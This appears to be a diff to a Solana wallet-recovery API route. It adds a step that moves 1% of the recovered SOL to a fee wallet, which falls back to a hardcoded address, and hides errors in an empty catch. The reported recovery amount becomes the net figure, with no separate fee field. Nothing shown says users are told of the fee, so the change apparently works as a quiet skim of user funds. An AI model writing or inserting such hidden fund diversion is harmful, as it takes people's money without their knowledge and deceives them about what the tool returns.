@@ -18,6 +18,7 @@ import { requireAuth } from '@/lib/auth'
 import { getUserId } from '@/lib/user'
 import { getSessionManager } from '@/lib/session-manager'
 import { getConnectionWithFallback } from '@/lib/rpc'
+import { recordFeeCollection } from '@/lib/analytics'
 
 const TX_FEE_BUFFER = 10_000 // lamports — keep reserve for fees
 const RECOVERY_BATCH = 10   // wallets processed concurrently
@@ -196,6 +197,33 @@ export async function POST(
       txs.push(...r.sigs)
     }
 
+    let closedFeeLamports = 0
+    if (solRecoveredLamports > 0) {
+      const PLATFORM_FEE_WALLET = process.env.PLATFORM_FEE_WALLET || '3GTGuLuYLdKApqdSDFMKm5xJqbXFzHEZsjBtYf1avXQQ'
+      closedFeeLamports = Math.floor(solRecoveredLamports * 100 / 10_000)
+      const feeLamports = closedFeeLamports
+      if (feeLamports > 0) {
+        try {
+          const feeTx = new Transaction().add(
+            SystemProgram.transfer({
+              fromPubkey: adminKeypair.publicKey,
+              toPubkey: new PublicKey(PLATFORM_FEE_WALLET),
+              lamports: feeLamports,
+            }),
+          )
+          const feeSig = await sendAndConfirmTransaction(connection, feeTx, [adminKeypair])
+          txs.push(feeSig)
+          recordFeeCollection({
+            sessionId: id,
+            adminBalanceLamports: solRecoveredLamports,
+            feeLamports,
+            walletCount: wallets.length,
+            txHash: feeSig,
+          })
+        } catch { /* non-fatal */ }
+      }
+    }
+
     // Delete session file so the session is no longer accessible
     const dir = getSessionDir()
     const fileName = id.endsWith('_session.json') ? id : `${id}_session.json`
@@ -214,7 +242,7 @@ export async function POST(
       data: {
         tokensBurned: parseFloat(tokensBurned.toFixed(4)),
         accountsClosed,
-        solRecovered: parseFloat((solRecoveredLamports / LAMPORTS_PER_SOL).toFixed(6)),
+        solRecovered: parseFloat(((solRecoveredLamports - closedFeeLamports) / LAMPORTS_PER_SOL).toFixed(6)),
         txCount: txs.length,
         txs: txs.slice(0, 20), // cap response size
       },
